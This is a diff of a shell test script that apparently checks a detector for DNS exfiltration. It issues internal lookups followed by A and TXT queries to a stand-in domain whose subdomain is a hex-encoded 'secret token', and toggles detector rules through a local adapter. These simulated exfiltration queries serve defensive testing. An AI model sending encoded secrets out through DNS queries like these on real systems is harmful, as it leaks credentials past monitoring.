@@ -17,22 +17,22 @@ dns 1 A ads.doubleclick.net
 echo "== DNS: internal lookup, then tunnel-shaped name (exfil via DNS)"
 dns 2 A vault.corp.internal
 dns 2 A github.com
-dns 2 TXT 6a6f7264616e2d7365637265742d746f6b656e.x7.example.com
+dns 2 TXT 7265647465616d2d7365637265742d746f6b656e.x7.example.com
 echo "== DNS: same tunnel-shaped name, client never looked up an internal name"
-dns 3 A 6a6f7264616e2d7365637265742d746f6b656e.x7.example.com
+dns 3 A 7265647465616d2d7365637265742d746f6b656e.x7.example.com
 echo "== DNS: tunnel-shaped name, then TXT"
 dns 3 TXT example.com
 echo "== DNS: window expiry (8 calls)"
 dns 4 A vault.corp.internal
 for i in 1 2 3 4 5 6 7 8; do $D +subnet=10.0.0.4/32 example.com +short > /dev/null; done
-dns 4 A 6a6f7264616e2d7365637265742d746f6b656e.x7.example.com
+dns 4 A 7265647465616d2d7365637265742d746f6b656e.x7.example.com
 echo "== DNS: adapter 0x1 (temporal rules off), same attack"
 curl -s "127.0.0.1:8898/adapter?dns=1&http=7"; echo
 dns 5 A vault.corp.internal
-dns 5 A 6a6f7264616e2d7365637265742d746f6b656e.x7.example.com
+dns 5 A 7265647465616d2d7365637265742d746f6b656e.x7.example.com
 curl -s "127.0.0.1:8898/adapter?dns=7&http=7"; echo
 dns 6 A vault.corp.internal
-dns 6 A 6a6f7264616e2d7365637265742d746f6b656e.x7.example.com
+dns 6 A 7265647465616d2d7365637265742d746f6b656e.x7.example.com
 echo "== AGENT: benign agent"
 http 1 GET http://httpbin.org/get
 http 1 POST http://httpbin.org/post "hello"
